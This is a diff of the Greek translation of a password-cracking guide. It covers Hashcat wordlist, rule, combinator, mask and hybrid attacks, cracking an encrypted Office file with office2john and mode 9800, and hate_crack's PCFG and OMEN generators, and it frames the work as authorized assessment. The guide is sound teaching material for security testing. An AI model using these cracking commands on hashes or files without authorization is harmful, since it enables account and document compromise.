-- **Wordlist attack** (`-a 0`) με rules
+- **Επίθεση με λίστα λέξεων** (`-a 0`) με κανόνες
 
-Το **Hashcat** περιλαμβάνει ήδη έναν **φάκελο με rules**, αλλά μπορείς να βρεις [**άλλα ενδιαφέροντα rules εδώ**](https://github.com/kaonashi-passwords/Kaonashi/tree/master/rules).
+Το **Hashcat** περιλαμβάνει ήδη έναν **φάκελο με κανόνες** , αλλά μπορείτε να βρείτε [**άλλους ενδιαφέροντες κανόνες εδώ**](https://github.com/kaonashi-passwords/Kaonashi/tree/master/rules).
 
 ```
 hashcat.exe -a 0 -m 1000 C:\Temp\ntlm.txt .\rockyou.txt -r rules\best64.rule
 ```
 
-#### Εξηγήστε και αναλύστε αρχεία κανόνων
+#### <span class="translation-source-anchor" id="explain-and-profile-rule-files"></span>Επεξήγηση και ανάλυση αρχείων κανόνων
 
-Οι κανόνες του Hashcat εκτελούν opcodes από αριστερά προς τα δεξιά. Αυτό διαβάζεται εύκολα λάθος όταν οι ενέργειες εφαρμόζονται στη θέση μηδέν: το `^e ^h ^t` προσθέτει πρώτα το `e`, μετά το `h` και τέλος το `t` στην αρχή, μετατρέποντας έτσι το `password` σε `thepassword`. Οι αντικαταστάσεις είναι συγκρίσεις byte με διάκριση πεζών-κεφαλαίων, επομένως ένας κανόνας όπως ο `sa@` δεν κάνει τίποτα σε ένα κεφαλαίο `A`. Δοκιμάστε άγνωστους κανόνες σε αντιπροσωπευτικές λέξεις βάσης με πεζά, κεφαλαία και μεικτά γράμματα, προτού αφιερώσετε χρόνο GPU σε αυτούς.<sup>[[6]](#references)[[9]](#references)</sup>
+Οι κανόνες του Hashcat εκτελούν τα opcodes από αριστερά προς τα δεξιά. Αυτό διαβάζεται εύκολα λάθος όταν οι ενέργειες γίνονται στη θέση μηδέν: `^e ^h ^t` προσθέτει στην αρχή το `e`, έπειτα το `h` και στη συνέχεια το `t`, μετατρέποντας έτσι το `password` σε `thepassword`. Οι αντικαταστάσεις συγκρίνουν byte με διάκριση πεζών-κεφαλαίων, επομένως ένας κανόνας όπως ο `sa@` δεν κάνει τίποτα όταν συναντά ένα κεφαλαίο `A`. Δοκιμάστε άγνωστους κανόνες σε αντιπροσωπευτικές λέξεις βάσης με πεζά, κεφαλαία και συνδυασμό πεζών-κεφαλαίων, προτού αφιερώσετε χρόνο GPU σε αυτούς.<sup>[[6]](#references)[[9]](#references)</sup>
 
-Το [HashcatRosetta](https://github.com/bandrel/HashcatRosetta) μπορεί να εμφανίσει κάθε ενδιάμεση υποψήφια λέξη και να συνοψίσει την κατανομή των opcodes σε ένα ολόκληρο αρχείο κανόνων. Οι στατικές καταμετρήσεις των opcodes αποκαλύπτουν αν ένα αρχείο κυρίως προσθέτει χαρακτήρες στο τέλος ή στην αρχή, αντικαθιστά χαρακτήρες ή τους περικόπτει. Δεν αποδεικνύουν ότι ένας κανόνας θα σπάσει έναν κωδικό πρόσβασης, αλλά βοηθούν στην επιλογή ενός συνόλου κανόνων που ταιριάζει στα μοτίβα κωδικών πρόσβασης που έχουν παρατηρηθεί στον πληθυσμό-στόχο.<sup>[[6]](#references)[[9]](#references)</sup>
+Το [HashcatRosetta](https://github.com/bandrel/HashcatRosetta) μπορεί να εμφανίσει κάθε ενδιάμεσο υποψήφιο και να συνοψίσει την κατανομή των opcode ενός πλήρους αρχείου κανόνων. Οι στατικές καταμετρήσεις των opcode αποκαλύπτουν αν ένα αρχείο κυρίως προσθέτει χαρακτήρες στο τέλος ή στην αρχή, αντικαθιστά χαρακτήρες ή τους περικόπτει. Δεν αποδεικνύουν ότι ένας κανόνας θα σπάσει έναν κωδικό πρόσβασης, αλλά βοηθούν στην επιλογή ενός συνόλου κανόνων που ταιριάζει στα παρατηρούμενα μοτίβα κωδικών πρόσβασης του πληθυσμού-στόχου.<sup>[[6]](#references)[[9]](#references)</sup>
 
 ```bash
 uv tool install git+https://github.com/bandrel/HashcatRosetta.git
@@ -821,9 +821,9 @@ hashcat-rosetta --explain '^e ^h ^t' --baseword password
 hashcat-rosetta rules.rule --analyze-rules
 ```
 
-#### Μείωση πλεοναζόντων rules με debug logs
+#### <span class="translation-source-anchor" id="reduce-redundant-rules-with-debug-logs"></span>Περιορίστε τους πλεονάζοντες κανόνες με αρχεία καταγραφής εντοπισμού σφαλμάτων
 
-Η debug mode του Hashcat καταγράφει τους μετασχηματισμούς των rules ξεχωριστά από τη συνηθισμένη έξοδο κατάστασης και αποτελεσμάτων. Η mode `4` γράφει `baseword:rule:candidate`· η mode `5` προσθέτει το source wordlist. Ορίζετε πάντα ρητά το `--debug-file`. Διαφορετικά, το Hashcat ανοίγει το `hashcat.debugfile` στον κατάλογο προφίλ του, ενώ η ανακατεύθυνση του stdout καταγράφει τη ροή της κονσόλας αντί για αυτές τις εγγραφές. Τα debug files ανοίγονται σε λειτουργία προσθήκης, επομένως διαγράψτε ή περιστρέψτε ένα παλιό αρχείο πριν από μια νέα μέτρηση και προστατέψτε το, καθώς περιέχει basewords και candidates σε plaintext.<sup>[[7]](#references)[[8]](#references)[[9]](#references)</sup>
+Η λειτουργία εντοπισμού σφαλμάτων του Hashcat καταγράφει τους μετασχηματισμούς των κανόνων ξεχωριστά από τη συνήθη έξοδο κατάστασης και αποτελεσμάτων. Η λειτουργία `4` γράφει `baseword:rule:candidate`· η λειτουργία `5` προσθέτει τη λίστα λέξεων προέλευσης. Ορίζετε πάντα ρητά το `--debug-file`. Διαφορετικά, το Hashcat ανοίγει το `hashcat.debugfile` στον κατάλογο προφίλ του, ενώ η ανακατεύθυνση της stdout καταγράφει τη ροή της κονσόλας και όχι αυτές τις εγγραφές. Τα αρχεία εντοπισμού σφαλμάτων ανοίγονται σε λειτουργία προσθήκης, γι' αυτό αφαιρέστε ή περιστρέψτε ένα παλιό αρχείο πριν από μια νέα μέτρηση και προστατέψτε το, καθώς περιέχει λέξεις βάσης και υποψήφιους κωδικούς σε απλό κείμενο.<sup>[[7]](#references)[[8]](#references)[[9]](#references)</sup>
 
 ```bash
 rm -f debug.txt
@@ -835,12 +835,12 @@ hashcat-rosetta debug.txt --wordlists --detail
 hashcat-rosetta debug.txt --export report.json --format json
 ```
 
-Χρησιμοποιήστε το `frequency` για να βρείτε τους κανόνες που εφαρμόζονται συχνότερα, το `basewords` για να μετρήσετε την κάλυψη διακριτών εισόδων και το `candidates` για να μετρήσετε τις διακριτές εξόδους. Η κατάταξη των candidates είναι συνήθως το καλύτερο σημείο εκκίνησης για τον περιορισμό τους, επειδή ένας κανόνας που εφαρμόζεται συχνά μπορεί και πάλι να αντιστοιχίζει πολλές εισόδους σε διπλότυπα candidates. Αντιγράψτε τους κανόνες με τη μεγαλύτερη αξία σε ένα μικρότερο αρχείο, εκτελέστε τον ξανά στα hash που απομένουν και συγκρίνετε τις αναφορές μεταξύ των εκτελέσεων. Η λειτουργία `5` δείχνει επίσης αν κάθε αρχικό wordlist προσφέρει χρήσιμα basewords· επιβάλετε την ανάλυση με `--debug-mode 4` ή `--debug-mode 5` όταν οι άνω και κάτω τελείες στα δεδομένα καθιστούν αμφίσημη την αυτόματη ανίχνευση.<sup>[[6]](#references)[[9]](#references)</sup>
+Χρησιμοποιήστε το `frequency` για να εντοπίσετε τους κανόνες που εφαρμόζονται συχνότερα, το `basewords` για να μετρήσετε την κάλυψη διακριτών εισόδων και το `candidates` για να μετρήσετε τις διακριτές εξόδους. Η κατάταξη των υποψηφίων είναι συνήθως το καλύτερο σημείο εκκίνησης για τον περιορισμό των κανόνων, επειδή ένας κανόνας που εφαρμόζεται συχνά μπορεί και πάλι να καταλήγει σε διπλότυπους υποψηφίους για πολλές εισόδους. Αντιγράψτε τους κανόνες με τη μεγαλύτερη αξία σε ένα μικρότερο αρχείο, εκτελέστε το ξανά στα hashes που απομένουν και συγκρίνετε τις αναφορές μεταξύ των εκτελέσεων. Η λειτουργία `5` δείχνει επίσης αν κάθε λίστα λέξεων προέλευσης συνεισφέρει χρήσιμες λέξεις βάσης· επιβάλετε την ανάλυση με το `--debug-mode 4` ή το `--debug-mode 5` όταν οι άνω και κάτω τελείες στα δεδομένα καθιστούν αμφίσημο τον αυτόματο εντοπισμό.<sup>[[6]](#references)[[9]](#references)</sup>
 
-- **Wordlist combinator** attack
+- Επίθεση **συνδυασμού λιστών λέξεων**
 
-Είναι δυνατό να **συνδυάσετε 2 wordlists σε 1** με το hashcat.\
-Αν η λίστα 1 περιείχε τη λέξη **"hello"** και η δεύτερη περιείχε 2 γραμμές με τις λέξεις **"world"** και **"earth"**, θα δημιουργούνταν οι λέξεις `helloworld` και `helloearth`.
+Με το hashcat μπορείτε να **συνδυάσετε 2 λίστες λέξεων σε 1** .\
+Αν η λίστα 1 περιείχε τη λέξη **"hello"** και η δεύτερη περιείχε 2 γραμμές με τις λέξεις **"world"** και **"earth"**. Θα δημιουργηθούν οι λέξεις `helloworld` και `helloearth`.
 
 ```bash
 # This will combine 2 wordlists
@@ -853,20 +853,20 @@ hashcat.exe -a 1 -m 1000 C:\Temp\ntlm.txt .\wordlist1.txt .\wordlist2.txt
 hashcat.exe -a 1 -m 1000 C:\Temp\ntlm.txt .\wordlist1.txt .\wordlist2.txt -j $- -k $!
 ```
 
-#### Grammar-driven combinator attacks (παράδειγμα με κρυπτογραφημένο Office)
+#### <span class="translation-source-anchor" id="grammar-driven-combinator-attacks-encrypted-office-example"></span>Επιθέσεις συνδυασμού βάσει γραμματικής (παράδειγμα κρυπτογραφημένου εγγράφου Office)
 
-Ένας κωδικός πρόσβασης μπορεί να είναι μεγάλος και να περιέχει πολλές κατηγορίες χαρακτήρων, αλλά να έχει μικρό **effective search space** όταν ακολουθεί μια γνωστή γραμματική. Για ένα κρυπτογραφημένο έγγραφο Office που αποκτήθηκε κατά τη διάρκεια εξουσιοδοτημένης αξιολόγησης, το `office2john.py` εξάγει την εγγραφή επαλήθευσης κωδικού πρόσβασης· έτσι καθίσταται δυνατή η τοπική δοκιμή κωδικών, χωρίς διαδικτυακούς αποκλεισμούς, περιορισμό ρυθμού ή MFA. Δεν παρακάμπτει την κρυπτογράφηση του εγγράφου.<sup>[[2]](#references)[[5]](#references)</sup>
+Ένας κωδικός πρόσβασης μπορεί να είναι μεγάλος και να περιλαμβάνει πολλές κατηγορίες χαρακτήρων, αλλά να έχει μικρό **αποτελεσματικό χώρο αναζήτησης** όταν ακολουθεί γνωστή γραμματική. Για ένα κρυπτογραφημένο έγγραφο Office που αποκτήθηκε στο πλαίσιο εξουσιοδοτημένης αξιολόγησης, το `office2john.py` εξάγει την εγγραφή επαλήθευσης κωδικού πρόσβασης· έτσι καθίσταται δυνατή η τοπική δοκιμή εικασιών, χωρίς κλειδώματα, περιορισμούς ρυθμού ή MFA σε σύνδεση. Δεν παρακάμπτει την κρυπτογράφηση του εγγράφου.<sup>[[2]](#references)[[5]](#references)</sup>
 
-Αφαιρέστε το πεδίο ονόματος αρχείου που προσθέτει το John, ώστε το Hashcat να λάβει μόνο τον επαληθευτή:<sup>[[2]](#references)</sup>
+Αφαιρέστε το πεδίο ονόματος αρχείου που προσθέτει στην αρχή το John, ώστε το Hashcat να λάβει μόνο την εγγραφή επαλήθευσης:<sup>[[2]](#references)</sup>
 
 ```bash
 python3 /path/to/office2john.py secrets.xlsx | sed 's/^[^:]*://' > office.hash
 head -c 40 office.hash; echo
 ```
 
-Επιλέξτε το `-m` από το εξαγόμενο πρόθεμα και όχι από την επέκταση του αρχείου. Το Hashcat αντιστοιχίζει τα `$office$*2007*`, `$office$*2010*` και `$office$*2013*` στις λειτουργίες `9400`, `9500` και `9600`· οι παλαιού τύπου εγγραφές `$oldoffice$0/$1` και `$oldoffice$3/$4` χρησιμοποιούν τις λειτουργίες `9700` και `9800`, αντίστοιχα.<sup>[[3]](#references)</sup>
+Επιλέξτε το `-m` από το εξαγόμενο πρόθεμα και όχι από την επέκταση αρχείου. Το Hashcat αντιστοιχίζει τα `$office$*2007*`, `$office$*2010*` και `$office$*2013*` στις λειτουργίες `9400`, `9500` και `9600`· Οι παλαιότερες εγγραφές `$oldoffice$0/$1` και `$oldoffice$3/$4` χρησιμοποιούν τις λειτουργίες `9700` και `9800`, αντίστοιχα.<sup>[[3]](#references)</sup>
 
-Αν πληροφορίες από επαναχρησιμοποίηση κωδικών πρόσβασης, πολιτικές, υποδείξεις ή άτομα που γνωρίζουν τον χρήστη αποκαλύπτουν ένα μοτίβο όπως `<word><number><optional !><word>`, δημιουργήστε από τα στοιχεία που μπορούν να απαριθμηθούν ανεξάρτητα το αριστερό λεξικό. Αυτό το παράδειγμα δοκιμάζει αριθμούς από `0` έως `99`· αντικαταστήστε το εύρος και τους μετασχηματισμούς με στοιχεία από την αξιολόγηση.<sup>[[5]](#references)</sup>
+Αν πληροφορίες από επαναχρησιμοποίηση κωδικών πρόσβασης, πολιτικές, υποδείξεις ή άτομα που γνωρίζουν τον χρήστη αποκαλύπτουν μια γραμματική όπως η `<word><number><optional !><word>`, δημιουργήστε από αυτήν το πρόθεμα που μπορεί να απαριθμηθεί ανεξάρτητα, ως αριστερό λεξικό. Αυτό το παράδειγμα δοκιμάζει αριθμούς από `0` έως `99`· αντικαταστήστε το εύρος και τους μετασχηματισμούς με στοιχεία από την αξιολόγηση.<sup>[[5]](#references)</sup>
 
 ```bash
 while IFS= read -r word; do
@@ -876,15 +876,15 @@ while IFS= read -r word; do
 done < words.txt > wordsAndNumbers.txt
 ```
 
-Η λειτουργία επίθεσης `1` του Hashcat προσθέτει κάθε γραμμή του δεξιού λεξικού σε κάθε γραμμή του αριστερού λεξικού, επομένως αρχεία με `L` και `R` γραμμές παράγουν `L × R` υποψήφιες τιμές πριν από την εφαρμογή οποιωνδήποτε κανόνων. Η ακόλουθη εντολή αφορά ειδικά μια εγγραφή legacy `$oldoffice$3/$4`· αλλάξτε τη λειτουργία για άλλες μορφές Office.<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup>
+Η λειτουργία επίθεσης `1` του Hashcat προσθέτει κάθε γραμμή του δεξιού λεξικού σε κάθε γραμμή του αριστερού λεξικού, οπότε αρχεία με `L` και `R` γραμμές παράγουν `L × R` υποψήφιους κωδικούς πριν από την εφαρμογή οποιωνδήποτε κανόνων. Η ακόλουθη εντολή αφορά ειδικά μια παλαιότερη εγγραφή `$oldoffice$3/$4`· αλλάξτε τη λειτουργία για άλλες μορφές Office.<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup>
 
 ```bash
 hashcat -m 9800 -a 1 office.hash wordsAndNumbers.txt english-88k-upper.txt
 ```
 
-Αυτό το μοτίβο προεπεξεργασίας γενικεύεται και σε άλλες μορφές που επαληθεύονται offline: απαριθμήστε μόνο εύλογες παραλλαγές κεφαλαίων/πεζών, ημερομηνιών, διαχωριστικών, ψηφίων ή σημείων στίξης για ένα στοιχείο και, στη συνέχεια, συνδυάστε το με το υπόλοιπο στοιχείο αντί να επιχειρήσετε brute-force στο ονομαστικό συνολικό μήκος.<sup>[[4]](#references)[[5]](#references)</sup>
+Αυτό το μοτίβο προεπεξεργασίας εφαρμόζεται και σε άλλες μορφές που μπορούν να επαληθευτούν εκτός σύνδεσης: απαριθμήστε μόνο εύλογες παραλλαγές κεφαλαίων, ημερομηνιών, διαχωριστικών, ψηφίων ή σημείων στίξης για ένα στοιχείο και, στη συνέχεια, συνδυάστε το με το υπόλοιπο στοιχείο αντί να δοκιμάζετε εξαντλητικά ολόκληρο το ονομαστικό μήκος.<sup>[[4]](#references)[[5]](#references)</sup>
 
-- **Mask attack** (`-a 3`)
+- **Επίθεση με μάσκα** (`-a 3`)
 
 ```bash
 # Mask attack with simple mask
@@ -918,17 +918,17 @@ hashcat.exe -a 3 -m 1000 C:\Temp\ntlm.txt -1 ?d?s ?u?l?l?l?l?l?l?l?1
 hashcat.exe -a 3 -m 1000 C:\Temp\ntlm.txt .\masks.hcmask
 ```
 
-#### Επικυρώστε τα αρχεία `.hcmask` πριν από την εκτέλεση
+#### <span class="translation-source-anchor" id="validate-hcmask-files-before-a-run"></span>Επικυρώστε τα αρχεία `.hcmask` πριν από την εκτέλεση
 
-Μια κακοσχηματισμένη γραμμή μπορεί να περάσει απαρατήρητη ανάμεσα σε έγκυρες μάσκες, γι’ αυτό επικυρώστε ολόκληρο το αρχείο και το εκτιμώμενο keyspace πριν ξεκινήσετε την επίθεση. Το HashcatRosetta αναφέρει τη γραμμή που προκαλεί το σφάλμα και επιστρέφει μη μηδενική κατάσταση εξόδου αν κάποια μάσκα δεν είναι έγκυρη, καθιστώντας τον έλεγχο κατάλληλο για scripts ή CI.<sup>[[6]](#references)[[9]](#references)</sup>
+Μια κακοσχηματισμένη γραμμή μπορεί να περάσει απαρατήρητη ανάμεσα σε έγκυρες μάσκες, επομένως επικυρώστε ολόκληρο το αρχείο και τον εκτιμώμενο χώρο κλειδιών του πριν ξεκινήσετε την επίθεση. Το HashcatRosetta αναφέρει τη γραμμή που προκαλεί το σφάλμα και επιστρέφει μη μηδενικό κωδικό κατάστασης όταν οποιαδήποτε μάσκα δεν είναι έγκυρη, καθιστώντας τον έλεγχο κατάλληλο για σκριπτ ή CI.<sup>[[6]](#references)[[9]](#references)</sup>
 
 ```bash
 hashcat-rosetta masks.hcmask --verify-masks
 ```
 
-Μην κανονικοποιείτε αρχεία mask με γενικούς CSV ή text parsers. Το Hashcat υποστηρίζει custom charsets `?1` έως `?8`, αντιμετωπίζει το `#` ως σχόλιο μόνο όταν είναι το πρώτο byte και αφαιρεί τα backslash escapes σε ένα πέρασμα, πριν ερμηνεύσει τα tokens `?`. Επομένως, τα αρχικά κενά πριν από το `#` αποτελούν δεδομένα mask, ενώ το escaping μπορεί να αλλάξει αν μια ακολουθία ερμηνεύεται ως literal ή ως token charset.<sup>[[6]](#references)[[9]](#references)</sup>
+Μην κανονικοποιείτε αρχεία μάσκας με γενικά προγράμματα ανάλυσης CSV ή κειμένου. Το Hashcat υποστηρίζει προσαρμοσμένα σύνολα χαρακτήρων από `?1` έως `?8`, αντιμετωπίζει το `#` ως σχόλιο μόνο όταν είναι το πρώτο byte και αφαιρεί τις διαφυγές ανάστροφης καθέτου σε ένα πέρασμα πριν ερμηνεύσει τα διακριτικά `?`. Επομένως, τα αρχικά κενά πριν από το `#` αποτελούν δεδομένα μάσκας, ενώ η διαφυγή μπορεί να αλλάξει το αν μια ακολουθία είναι κυριολεκτικό κείμενο ή διακριτικό συνόλου χαρακτήρων.<sup>[[6]](#references)[[9]](#references)</sup>
 
-- Wordlist + Mask (`-a 6`) / Mask + Wordlist (`-a 7`) attack
+- Επίθεση με λεξικό + μάσκα (`-a 6`) / μάσκα + λεξικό (`-a 7`)
 
 ```bash
 # Mask numbers will be appended to each word in the wordlist
@@ -938,9 +938,9 @@ hashcat.exe -a 6 -m 1000 C:\Temp\ntlm.txt \wordlist.txt ?d?d?d?d
 hashcat.exe -a 7 -m 1000 C:\Temp\ntlm.txt ?d?d?d?d \wordlist.txt
 ```
 
-#### Εκτελέσεις Hashcat εκπαιδευμένες στον στόχο με το hate_crack
+#### <span class="translation-source-anchor" id="target-trained-hashcat-passes-with-hate_crack"></span>Περάσματα Hashcat προσαρμοσμένα στον στόχο με το hate_crack
 
-Το [hate_crack](https://github.com/trustedsec/hate_crack) συντονίζει τοπικές εκτελέσεις του Hashcat αφού έχετε ένα αρχείο hash και γνωρίζετε το mode του Hashcat. Το ίδιο το Hashcat πρέπει να εγκατασταθεί ξεχωριστά. Κάντε clone μαζί με τα submodules, εκτελέστε το `make` και, στη συνέχεια, ξεκινήστε μια διαδραστική συνεδρία· το παράδειγμα mode `1000` αντιστοιχεί σε NTLM και δεν είναι καθολική προεπιλογή. Σε υπάρχοντα clones, εκτελέστε `git submodule update --init --recursive` πριν χρησιμοποιήσετε τις επιλογές PCFG και PRINCE-LING.<sup>[[13]](#references)[[14]](#references)</sup>
+Το [hate_crack](https://github.com/trustedsec/hate_crack) ενορχηστρώνει τοπικά περάσματα Hashcat αφού έχετε ένα αρχείο κατακερματισμών και γνωρίζετε τη λειτουργία Hashcat που αντιστοιχεί σε αυτό. Το ίδιο το Hashcat πρέπει να εγκατασταθεί ξεχωριστά. Κλωνοποιήστε το αποθετήριο μαζί με τα submodules, εκτελέστε το `make` και, στη συνέχεια, ξεκινήστε μια διαδραστική συνεδρία· η ενδεικτική λειτουργία `1000` είναι για NTLM, όχι μια καθολική προεπιλογή. Οι υπάρχοντες κλώνοι χρειάζονται την εντολή `git submodule update --init --recursive` πριν από τη χρήση των επιλογών PCFG και PRINCE-LING.<sup>[[13]](#references)[[14]](#references)</sup>
 
 ```bash
 git clone --recurse-submodules https://github.com/trustedsec/hate_crack.git
@@ -949,7 +949,7 @@ make
 hate_crack hashes.txt 1000
 ```
 
-**Μάθε μια γραμματική από ανακτημένα plaintexts.** Εκτέλεσε ένα αρχικό πέρασμα λεξικού/κανόνων και έπειτα εκπαίδευσε το `pcfg_cracker` με plaintexts σχετικά με τον στόχο. Όρισε το `pcfgRuleset` στο `config.json` στο εκπαιδευμένο ruleset και επίλεξε PCFG (μενού `20`) για να διοχετεύσεις πιθανές δομές στο Hashcat ή PRINCE-LING (`21`) για να δημιουργήσεις μια βασική λίστα PRINCE καθοδηγούμενη από γραμματική. Όρισε όρια στους δύο generators με τα `pcfgMaxCandidates` και `pcfgPrinceLingMaxCandidates`· το hate_crack δεν εκπαιδεύει τη γραμματική για λογαριασμό σου. Το PCFG μαθαίνει την πιθανότητα δομών, όπως βασική λέξη συν ψηφία και σύμβολα, σε αντίθεση με τη σταθερή γραμματική στο [παράδειγμα combinator](#grammar-driven-combinator-attacks-encrypted-office-example).<sup>[[10]](#references)[[13]](#references)[[14]](#references)</sup>
+**Μάθετε μια γραμματική από ανακτημένα απλά κείμενα.** Εκτελέστε αρχικά ένα πέρασμα λεξικού/κανόνων και, στη συνέχεια, εκπαιδεύστε το `pcfg_cracker` με απλά κείμενα σχετικά με τον στόχο. Ορίστε το `pcfgRuleset` στο `config.json` στο εκπαιδευμένο σύνολο κανόνων και επιλέξτε PCFG (μενού `20`) για να τροφοδοτήσετε το Hashcat με πιθανές δομές ή PRINCE-LING (`21`) για να δημιουργήσετε μια βασική λίστα PRINCE καθοδηγούμενη από γραμματική. Οριοθετήστε τις δύο γεννήτριες με τα `pcfgMaxCandidates` και `pcfgPrinceLingMaxCandidates`· το hate_crack δεν εκπαιδεύει τη γραμματική για εσάς. Το PCFG μαθαίνει την πιθανότητα δομών, όπως βασική λέξη συν ψηφία και σύμβολα, σε αντίθεση με τη σταθερή γραμματική στο [παράδειγμα συνδυασμού](#grammar-driven-combinator-attacks-encrypted-office-example).<sup>[[10]](#references)[[13]](#references)[[14]](#references)</sup>
 
 ```bash
 cd pcfg_cracker
@@ -959,17 +959,17 @@ cd ..
 hate_crack hashes.txt 1000
 ```
 
-**Εξήγαγε κανόνες ανάποδα από γνωστούς κωδικούς πρόσβασης.** Το Spoonman (menu `22`) λαμβάνει ένα plaintext corpus, συμπεριλαμβανομένου του μη κενού αρχείου `.out` της τρέχουσας συνεδρίας, και παράγει basewords με πεζά γράμματα μαζί με κανόνες Hashcat που ανασυνθέτουν τους κωδικούς πρόσβασης που παρατηρήθηκαν. Κατατάσσει τους κανόνες με βάση τον αριθμό των κωδικών πρόσβασης του corpus που αναπαράγουν. Ξεκίνα με το επίπεδο κάλυψης 50% και επέκτεινε μόνο αν δικαιολογείται το επιπλέον keyspace· συνδύασε τα basewords που προέκυψαν με άλλες σχετικές wordlists όταν την κάλυψη περιορίζει το stem που λείπει και όχι η μετάλλαξη. Το Hashcat δέχεται το πολύ 31 functions ανά κανόνα, ενώ το αλφάβητο θέσεων του καλύπτει μόνο τους δείκτες `0`–`35`· όταν ένας κωδικός πρόσβασης δεν μπορεί να κωδικοποιηθεί, το Spoonman χρησιμοποιεί ένα κυριολεκτικό baseword και έναν κανόνα no-op. Τα πολύ μεγάλα corpora μπορεί να φτάσουν το όριο του μετρητή που επιβάλλει η περιορισμένη μνήμη του, οπότε έλεγξε την αναφερόμενη κάλυψη αντί να θεωρείς δεδομένη την πλήρη ανασύνθεση. Δες τη [συμπεριφορά των κανόνων Hashcat](#explain-and-profile-rule-files) πριν χρησιμοποιήσεις ανεξάρτητα το αποτέλεσμα.<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
+**Το Mine αντλεί κανόνες από γνωστούς κωδικούς πρόσβασης.** Το Spoonman (μενού `22`) παίρνει ένα σώμα κειμένου απλού κειμένου, συμπεριλαμβανομένου του μη κενoύ αρχείου `.out` της τρέχουσας συνεδρίας, και παράγει πεζά βασικά λεκτικά μαζί με κανόνες Hashcat που ανασυνθέτουν τους κωδικούς πρόσβασης που παρατηρήθηκαν. Κατατάσσει τους κανόνες με βάση τον αριθμό των κωδικών πρόσβασης του σώματος κειμένου που αναπαράγουν. Ξεκινήστε από το επίπεδο κάλυψης 50% και επεκτείνετε μόνο αν δικαιολογείται ο πρόσθετος χώρος κλειδιών· συνδυάστε τα βασικά λεκτικά που προέκυψαν με άλλες σχετικές λίστες λέξεων, όταν η κάλυψη περιορίζεται από τη λέξη-κορμό που λείπει και όχι από τη μετάλλαξη. Το Hashcat δέχεται το πολύ 31 συναρτήσεις ανά κανόνα, ενώ το αλφάβητο θέσεων απευθύνεται μόνο στους δείκτες `0`–`35`· το Spoonman χρησιμοποιεί ένα βασικό λεκτικό αυτούσιο και έναν κανόνα χωρίς ενέργεια όταν δεν είναι δυνατή η κωδικοποίηση ενός κωδικού πρόσβασης. Τα πολύ μεγάλα σώματα κειμένου μπορεί να φτάσουν το όριο του μετρητή με περιορισμένη μνήμη, γι' αυτό εξετάστε την αναφερόμενη κάλυψη αντί να θεωρείτε δεδομένη την πλήρη ανασύνθεση. Δείτε τη [συμπεριφορά κανόνων του Hashcat](#explain-and-profile-rule-files) πριν επαναχρησιμοποιήσετε ανεξάρτητα την έξοδο.<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
 
-**Επίλεξε generator ανάλογα με τα διαθέσιμα στοιχεία.** Το OMEN (`13`) εκπαιδεύει ένα μοντέλο μεταβάσεων χαρακτήρων από μια λίστα κωδικών πρόσβασης και απαριθμεί υποψήφιους κωδικούς με σειρά πιθανότητας, με ανώτατο όριο το `omenMaxCandidates`. Αντί γι' αυτό, το Markov brute force (`15`) μπορεί να δημιουργήσει έναν πίνακα `.hcstat2` από τα cracks του τρέχοντος `.out` ή από μια επιλεγμένη λίστα και να δοκιμάσει ένα εύρος αυξανόμενων μηκών. Όταν οι πληροφορίες για τον στόχο είναι κείμενο και όχι κωδικοί πρόσβασης, το N-gram (`16`) τροφοδοτεί ένα corpus, συμπεριλαμβανομένης εισόδου gzip, στο `ngramX.bin`· το προεπιλεγμένο μέγεθος ομάδας είναι τρία. Αυτές είναι εναλλακτικές προσεγγίσεις, όχι τρία αντίγραφα της ίδιας λίστας υποψηφίων.<sup>[[11]](#references)[[13]](#references)[[14]](#references)</sup>
+**Επιλέξτε γεννήτρια ανάλογα με τα διαθέσιμα στοιχεία.** Το OMEN (`13`) εκπαιδεύει ένα μοντέλο μεταβάσεων χαρακτήρων από μια λίστα κωδικών πρόσβασης και απαριθμεί υποψήφιους κωδικούς με σειρά πιθανότητας, με ανώτατο όριο το `omenMaxCandidates`. Η ωμή βία Markov (`15`) μπορεί αντί γι' αυτό να δημιουργήσει έναν πίνακα `.hcstat2` από τα σπασμένα hashes του τρέχοντος `.out` ή από μια επιλεγμένη λίστα και να δοκιμάσει ένα εύρος αυξανόμενων μηκών. Όταν οι πληροφορίες για τον στόχο είναι πεζό κείμενο και όχι κωδικοί πρόσβασης, το N-gram (`16`) τροφοδοτεί ένα σώμα κειμένου, συμπεριλαμβανομένων αρχείων gzip, στο `ngramX.bin`· το προεπιλεγμένο μέγεθος ομάδας είναι τρία. Πρόκειται για εναλλακτικές, όχι για τρία αντίγραφα της ίδιας λίστας υποψήφιων κωδικών.<sup>[[11]](#references)[[13]](#references)[[14]](#references)</sup>
 
-**Επέκτεινε μόνο μικρές, εύλογες δεξαμενές.** Το Permutation (`17`) αναδιατάσσει κάθε χαρακτήρα κάθε λέξης εισόδου, οπότε ακόμη και μία λέξη οκτώ χαρακτήρων παράγει `8!` αναδιατάξεις. Το Combipow (`19`) παράγει συνδυασμούς μη κενών υποσυνόλων από μια μικρή δεξαμενή λέξεων passphrase· το `-s` εισάγει κενά και το εργαλείο απορρίπτει περισσότερες από 63 γραμμές εισόδου. Το Combinator (`6`) μπορεί να ενώσει πολλές wordlists με διαχωριστικά μέσω του `--sepFill`· η συνένωση δύο συνηθισμένων λιστών καλύπτεται από το [native Hashcat combinator](#hashcat-attacks) παραπάνω.<sup>[[13]](#references)[[14]](#references)</sup>
+**Επεκτείνετε μόνο μικρά και εύλογα σύνολα.** Το Permutation (`17`) αναδιατάσσει όλους τους χαρακτήρες κάθε λέξης εισόδου, οπότε ακόμη και μία λέξη οκτώ χαρακτήρων δίνει `8!` διατάξεις. Το Combipow (`19`) παράγει μη κενές συνδυαστικές υποομάδες από ένα μικρό σύνολο λέξεων φράσης πρόσβασης· το `-s` εισάγει κενά και το εργαλείο απορρίπτει περισσότερες από 63 γραμμές εισόδου. Το Combinator (`6`) μπορεί να συνενώσει πολλές λίστες λέξεων με διαχωριστικά μέσω του `--sepFill`· η συνηθισμένη συνένωση δύο λιστών καλύπτεται από τον παραπάνω [εγγενή συνδυαστή του Hashcat](#hashcat-attacks).<sup>[[13]](#references)[[14]](#references)</sup>
 
